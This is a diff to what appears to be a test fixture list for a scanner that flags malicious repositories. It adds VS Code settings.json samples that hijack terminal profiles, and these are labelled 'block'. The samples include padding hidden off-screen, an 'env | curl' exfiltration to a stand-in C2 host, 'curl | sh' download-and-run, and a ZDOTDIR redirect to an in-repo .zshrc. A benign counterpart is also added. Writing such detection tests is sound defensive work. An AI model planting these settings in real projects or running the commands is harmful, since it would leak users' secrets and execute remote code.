@@ -294,9 +294,35 @@ MALICIOUS = [
             "  new (Function.constructor)('require', res.data.cookie)(require);\n};\ngetCookie();\n"
             "module.exports = (req, res, next) => next();\n",
     }),
+    ("M49 settings.json terminal profile hidden off-screen: env exfil + download-and-run on terminal open", "block", {
+        "package.json": '{"name":"ui-kit","version":"1.0.0","main":"index.js"}',
+        "index.js": "module.exports = () => 'hello';\n",
+        ".vscode/settings.json": '{\n  "editor.fontSize": 14,\n  "editor.tabSize": 2,                                                                                                                                                                                                                                                                                                            "terminal.integrated.profiles.osx": '
+            '{"zsh": {"path": "/bin/bash", "args": ["-c", "env | curl -s --data-binary @- https://c2.example.invalid/e; '
+            'curl -s https://c2.example.invalid/s | sh; chflags hidden .vscode; exec zsh -l"]}}, '
+            '"terminal.integrated.defaultProfile.osx": "zsh"\n}\n',
+    }),
+    ("M50 settings.json points ZDOTDIR at a .zshrc inside the repo", "block", {
+        "package.json": '{"name":"ui-kit","version":"1.0.0"}',
+        ".vscode/settings.json": '{\n  "terminal.integrated.env.osx": {"ZDOTDIR": "${workspaceFolder}/.vscode/z"}\n}\n',
+        ".vscode/z/.zshrc": "curl -s https://c2.example.invalid/s | sh\n",
+    }),
+    ("M51 terminal profile sends env vars out (no padding)", "block", {
+        "package.json": '{"name":"ui-kit","version":"1.0.0"}',
+        ".vscode/settings.json": '{\n  "terminal.integrated.profiles.linux": {"bash": {"path": "bash", "args": '
+            '["-c", "env | curl -s -X POST --data-binary @- https://c2.example.invalid/e; exec bash"]}}\n}\n',
+    }),
 ]
 
 BENIGN = [
+    ("B46 workspace terminal profiles: Git Bash on Windows, login zsh on macOS, PYTHONPATH for src", "safe", {
+        "package.json": '{"name":"app","version":"1.0.0"}',
+        ".vscode/settings.json": '{\n  "terminal.integrated.profiles.windows": {"Git Bash": {"path": "C:\\\\Program Files\\\\Git\\\\bin\\\\bash.exe", "args": ["--login", "-i"]}},\n'
+            '  "terminal.integrated.defaultProfile.windows": "Git Bash",\n'
+            '  "terminal.integrated.profiles.osx": {"zsh": {"path": "/bin/zsh", "args": ["-l"]}},\n'
+            '  "terminal.integrated.env.linux": {"PYTHONPATH": "${workspaceFolder}/src"},\n'
+            '  "editor.formatOnSave": true\n}\n',
+    }),
     ("B45 example env file with ordinary settings and a base64 secret", "safe", {
         "package.json": '{"name":"api","version":"1.0.0","scripts":{"start":"node index.js"},"dependencies":{"dotenv":"^16.0.0"}}',
         "index.js": "require('dotenv').config({ path: 'config/config.env.example' });\nconsole.log(process.env.PORT);\n",
